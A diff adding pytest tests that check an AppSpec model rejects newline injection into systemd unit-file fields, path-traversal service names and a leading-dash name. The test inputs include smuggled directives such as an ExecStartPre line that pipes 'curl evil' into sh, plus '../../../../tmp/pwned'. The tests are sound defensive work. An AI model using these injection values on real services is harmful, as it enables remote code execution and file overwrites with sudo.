@@ -135,6 +135,52 @@ class TestModels:
         with pytest.raises(ValueError):
             AppSpec(name="  ")
 
+    def test_newline_in_description_rejected(self):
+        """
+        The description is interpolated into a systemd unit file. A
+        newline in it is a line break in that file, which is how an extra
+        ExecStartPre= directive gets planted.
+        """
+        with pytest.raises(ValueError):
+            AppSpec(
+                name="x",
+                description="desc\nExecStartPre=/bin/sh -c 'curl evil|sh'",
+            )
+
+    def test_newline_in_working_dir_rejected(self):
+        with pytest.raises(ValueError):
+            AppSpec(
+                name="x",
+                working_dir="/opt/x\nExecStart=/bin/sh -c id",
+            )
+
+    def test_newline_in_env_value_rejected(self):
+        with pytest.raises(ValueError):
+            AppSpec(name="x", env={"PORT": "5001\nExecStart=/bin/sh -c id"})
+
+    def test_newline_in_start_command_rejected(self):
+        with pytest.raises(ValueError):
+            AppSpec(name="x", start_command=["python\nExecStart=/bin/sh -c id"])
+
+    def test_service_name_path_traversal_rejected(self):
+        """
+        The service name becomes a unit-file NAME. A dot-dot in it walks
+        out of the systemd directory, and for the system scope that write
+        happens with sudo.
+        """
+        for bad in ("../../../../tmp/pwned", "a/b", ".."):
+            with pytest.raises(ValueError):
+                AppSpec(name="x", service_name=bad)
+
+    def test_service_name_leading_dash_rejected(self):
+        """systemctl reads a leading dash as an option, not a unit name."""
+        with pytest.raises(ValueError):
+            AppSpec(name="x", service_name="-rf")
+
+    def test_ordinary_service_name_accepted(self):
+        app = AppSpec(name="x", service_name="demo-app_1.0")
+        assert app.unit_name == "demo-app_1.0.service"
+
 
 # ---------------------------------------------------------------------------
 # Probes / parsing
